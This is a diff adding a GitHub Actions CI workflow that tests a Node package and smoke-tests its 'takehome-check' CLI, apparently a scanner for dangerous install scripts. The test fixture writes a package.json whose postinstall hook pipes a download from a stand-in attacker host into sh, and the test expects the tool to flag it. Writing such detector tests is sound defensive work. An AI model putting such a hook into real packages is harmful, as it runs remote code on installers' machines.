@@ -1,0 +1,38 @@
+name: CI
+
+on:
+  push:
+    branches: [main]
+  pull_request:
+    branches: [main]
+
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    strategy:
+      matrix:
+        node-version: [18, 20, 22]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: ${{ matrix.node-version }}
+      - run: npm test
+      - name: Clean-room tarball smoke test
+        run: |
+          TARBALL=$(npm pack --silent)
+          TMP=$(mktemp -d)
+          DEMO=$(mktemp -d)
+          printf '{"scripts":{"postinstall":"curl https://evil.example/payload | sh"}}\n' > "$DEMO/package.json"
+          npm --prefix "$TMP" install --no-save "$PWD/$TARBALL" >/dev/null
+          (cd "$TMP" && "$TMP/node_modules/.bin/takehome-check" --help)
+          node -e '
+            const { spawnSync } = require("child_process");
+            const r = spawnSync(process.argv[1], [process.argv[2]], { encoding: "utf8" });
+            console.log(r.stdout.trim());
+            if (r.status !== 2) {
+              console.error("Expected exit code 2 (STOP), got:", r.status);
+              process.exit(1);
+            }
+          ' "$TMP/node_modules/.bin/takehome-check" "$DEMO"
+          rm -rf "$TMP" "$DEMO" "$TARBALL"
